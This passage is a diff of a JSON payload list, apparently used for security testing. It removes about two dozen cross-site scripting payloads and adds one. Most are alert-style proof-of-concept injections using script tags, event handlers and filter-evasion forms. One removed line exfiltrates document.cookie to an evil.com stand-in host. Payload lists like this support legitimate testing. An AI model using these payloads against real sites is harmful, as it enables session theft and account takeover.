@@ -1,30 +1,7 @@
 {
   "xss": [
-    "<script>alert(1)</script>",
-    "<img src=x onerror=alert(1)>",
-    "\"><svg/onload=alert(1)>",
-    "<iframe src=javascript:alert(1)>",
-    "<body onload=alert(1337)>",
-    "';alert(1);//",
-    "<scr<script>ipt>alert(1)</scr</script>ipt>",
-    "<math><mtext></mtext><script>alert(1)</script></math>",
-    "<img src=1 href=1 onerror=\"javascript:alert(1)\">",
-    "\"><img src=x onerror=prompt(9)>",
-    "<details open ontoggle=confirm(1)>",
-    "<marquee onstart=alert(1)>",
-    "<object data=javascript:alert(1)>",
-    "<embed src=javascript:alert(1)>",
-    "<a href=javascript:alert(1)>Click</a>",
-    "<input autofocus onfocus=alert(1)>",
-    "<isindex action=javascript:alert(1)>",
-    "<video src onerror=alert(1)>",
-    "<audio src onerror=alert(1)>",
-    "<svg><animate onbegin=alert(1) attributeName=x dur=1s repeatCount=indefinite></animate></svg>",
-    "javascript:alert(1)//",
-    "<img src=x onerror=alert(1)>",
-    "<svg/onload=prompt(1)>",
-    "<div onmouseover='alert(2)'>Hover me</div>",
-    "<script>fetch('http://evil.com?cookie=' + document.cookie)</script>"
+    "'\"></script><script>alert(1)</>"
+
   ],
 
   "sqli": [
